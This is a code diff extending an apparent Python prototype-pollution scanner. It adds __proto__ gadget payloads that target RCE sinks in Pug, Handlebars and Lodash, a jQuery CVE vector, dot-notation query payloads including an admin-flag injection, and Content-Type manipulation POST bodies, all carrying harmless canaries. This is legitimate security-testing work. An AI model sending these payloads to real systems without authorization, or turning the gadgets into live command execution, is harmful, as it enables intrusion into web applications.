@@ -101,6 +101,31 @@ _DEEP_PAYLOADS = [
         "__proto__ outputFunctionName (RCE in EJS)",
         lambda c: {"__proto__": {"outputFunctionName": f"x;console.log('{c}')//"}},
     ),
+    # Pug/Jade RCE via block.type
+    (
+        "__proto__ Pug/Jade RCE (block.type)",
+        lambda c: {"__proto__": {"block": {"type": "Text", "val": f"`{c}`"}}},
+    ),
+    # Handlebars RCE via compileOptions
+    (
+        "__proto__ Handlebars RCE",
+        lambda c: {"__proto__": {"allowProtoMethodsByDefault": True, "allowProtoPropertiesByDefault": True, "polluted": c}},
+    ),
+    # Lodash template.variable
+    (
+        "__proto__ Lodash template.variable",
+        lambda c: {"__proto__": {"template": {"variable": f"x);console.log('{c}')//"}}},
+    ),
+    # jQuery CVE-2019-11358
+    (
+        "__proto__ jQuery extend",
+        lambda c: {"__proto__": {"jquery": c, "polluted": c}},
+    ),
+    # compileDebug (Pug debug mode)
+    (
+        "__proto__ Pug compileDebug",
+        lambda c: {"__proto__": {"compileDebug": True, "self": True, "polluted": c}},
+    ),
 ]
 
 
@@ -134,6 +159,10 @@ class PrototypePollutionScanner:
         # Phase 2: JSON body injection
         json_results = await self._test_json_body(url, session, is_node, baseline)
         results.extend(json_results)
+
+        # Phase 2b: Content-Type manipulation (urlencoded body with JSON-like data)
+        ct_results = await self._test_content_type_manipulation(url, session, is_node, baseline)
+        results.extend(ct_results)
 
         # Phase 3: Deep nested payloads (JSON only)
         deep_results = await self._test_deep_payloads(url, session, is_node, baseline)
@@ -183,9 +212,10 @@ class PrototypePollutionScanner:
         self, url: str, session: aiohttp.ClientSession, is_node: bool,
         baseline: Dict,
     ) -> List[PrototypePollutionResult]:
-        """Test prototype pollution via query parameters."""
+        """Test prototype pollution via query parameters (including dot-notation)."""
         results = []
 
+        # Standard bracket-notation payloads
         for technique, _, qp_gen in _PROTO_PAYLOADS:
             try:
                 canary = f"{_CANARY}_{technique[:8].replace(' ', '')}"
@@ -221,6 +251,40 @@ class PrototypePollutionScanner:
                             )
             except Exception as e:
                 logger.debug(f"Proto query test failed for {url}: {e}")
+
+        # Dot-notation payloads (Express qs parser parses dots into nested objects)
+        dot_payloads = [
+            ("dot __proto__", f"__proto__.polluted={_CANARY}_dot"),
+            ("dot constructor.prototype", f"constructor.prototype.polluted={_CANARY}_dot"),
+            ("dot nested a.__proto__", f"a.__proto__.polluted={_CANARY}_dot"),
+            ("dot __proto__.status", f"__proto__.status=200&__proto__.polluted={_CANARY}_dot"),
+            ("dot __proto__.admin", f"__proto__.admin=true&__proto__.polluted={_CANARY}_dot"),
+        ]
+        for technique, param_str in dot_payloads:
+            try:
+                canary = f"{_CANARY}_dot"
+                sep = "&" if "?" in url else "?"
+                test_url = f"{url}{sep}{param_str}"
+
+                async with self._semaphore:
+                    async with session.get(
+                        test_url,
+                        timeout=aiohttp.ClientTimeout(total=self.timeout),
+                        allow_redirects=True, ssl=False,
+                    ) as resp:
+                        status = resp.status
+                        body = await resp.text()
+                        vuln, conf = self._analyze_response(baseline, status, body, canary, is_node)
+                        if vuln:
+                            results.append(PrototypePollutionResult(
+                                url=url, technique=f"dot-notation: {technique}",
+                                vector=f"GET ?{param_str}",
+                                confidence=conf, vulnerable=True,
+                                details=f"Status: {status}, dot-notation pollution",
+                            ))
+            except Exception as e:
+                logger.debug(f"Proto dot-notation test failed: {e}")
+
         return results
 
     async def _test_json_body(
@@ -407,8 +471,55 @@ class PrototypePollutionScanner:
 
         return is_vuln, confidence
 
-    # ──────────────────────────────────────────────────────────
-    # Phase 4: URL path segment pollution
+    # ──────────────────────────────────────────────────────────    # Phase 2b: Content-Type manipulation
+    # ──────────────────────────────────────────────────────────────
+
+    async def _test_content_type_manipulation(
+        self, url: str, session: aiohttp.ClientSession, is_node: bool,
+        baseline: Dict,
+    ) -> List[PrototypePollutionResult]:
+        """Test prototype pollution with different Content-Types.
+
+        Some Express parsers auto-parse JSON from urlencoded or text/plain bodies.
+        """
+        results = []
+        canary = f"{_CANARY}_ct"
+        json_body = json.dumps({"__proto__": {"polluted": canary}})
+
+        ct_variants = [
+            ("application/x-www-form-urlencoded", f"__proto__[polluted]={canary}", "urlencoded_body"),
+            ("text/plain", json_body, "text_plain_json"),
+            ("application/x-www-form-urlencoded", json_body, "urlencoded_json_body"),
+            ("application/csp-report", json_body, "csp_report_json"),
+        ]
+
+        for ct, body, label in ct_variants:
+            try:
+                async with self._semaphore:
+                    async with session.post(
+                        url, data=body,
+                        headers={"Content-Type": ct},
+                        timeout=aiohttp.ClientTimeout(total=self.timeout),
+                        allow_redirects=True, ssl=False,
+                    ) as resp:
+                        status = resp.status
+                        resp_body = await resp.text()
+                        vuln, conf = self._analyze_response(baseline, status, resp_body, canary, is_node)
+                        if vuln:
+                            results.append(PrototypePollutionResult(
+                                url=url,
+                                technique=f"Content-Type manipulation ({label})",
+                                vector=f"POST Content-Type: {ct}",
+                                confidence=conf, vulnerable=True,
+                                details=f"Status: {status}, CT: {ct}",
+                            ))
+                            break  # One CT variant is enough
+            except Exception as e:
+                logger.debug(f"Proto CT test failed: {e}")
+
+        return results
+
+    # ──────────────────────────────────────────────────────────────    # Phase 4: URL path segment pollution
     # ──────────────────────────────────────────────────────────
 
     async def _test_path_segment(
